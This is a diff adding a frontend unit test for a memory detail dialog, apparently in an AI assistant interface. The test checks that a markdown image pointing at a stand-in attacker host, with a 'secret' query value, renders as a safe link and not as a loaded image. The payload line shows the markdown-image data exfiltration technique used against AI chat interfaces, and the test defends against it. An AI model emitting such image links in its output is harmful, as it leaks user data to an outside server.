@@ -49,6 +49,19 @@ describe('MemoryDetailDialog', () => {
         expect(screen.getByText(/alice prefers concise replies/i)).toBeInTheDocument();
     });
 
+    it('shows a picture from another site as a link', () => {
+        const content = '![Chart](https://attacker.example/a.png?q=secret)';
+
+        render(<MemoryDetailDialog memory={makeMemory({content})} onClose={vi.fn()} open={true} workspaceId={1} />);
+
+        const link = screen.getByRole('link', {name: 'Chart'});
+
+        expect(link).toHaveAttribute('href', 'https://attacker.example/a.png?q=secret');
+        expect(link).toHaveAttribute('target', '_blank');
+        expect(link).toHaveAttribute('rel', 'noopener noreferrer');
+        expect(screen.queryByRole('img')).not.toBeInTheDocument();
+    });
+
     it('invokes onClose when Close is clicked', async () => {
         const onClose = vi.fn();
 
